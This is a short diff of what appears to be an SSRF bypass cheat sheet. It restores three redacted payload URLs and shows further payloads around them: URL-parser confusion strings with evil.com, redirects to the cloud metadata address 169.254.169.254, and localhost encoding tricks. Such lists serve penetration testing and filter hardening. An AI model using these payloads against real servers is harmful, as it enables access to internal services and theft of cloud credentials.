@@ -370,7 +370,7 @@ http://customer.attacker.com/ (A record → 192.168.1.1)
 # URL parser confusion
 http://evil.com@127.0.0.1/
 http://127.0.0.1#evil.com
-http://<EMAIL-REDACTED>  (URL encoding)
+http://127.0.0.1%25@evil.com  (URL encoding)
 http://evil.com\.127.0.0.1/   (backslash)
 
 # Protocol confusion
@@ -385,7 +385,7 @@ https://allowlisted-domain.com → HTTP 301 → http://169.254.169.254/
 
 # Case variation / URL encoding
 http://Localhost/
-http://<EMAIL-REDACTED>/
+http://127.0.0.1%2F@evil.com/
 ```
 
 ### App-layer input-encoding bypass (filter sees one thing, fetcher another)
@@ -413,7 +413,7 @@ Full-read SSRF via this path-confusion reaches cloud-credential endpoints the di
 ### Schema/Protocol Bypasses
 ```
 # When only http/https allowed but implementation is loose
-http://169.254.169.254:<EMAIL-REDACTED>/
+http://169.254.169.254:80@evil.com/
 //169.254.169.254/
 ```
 
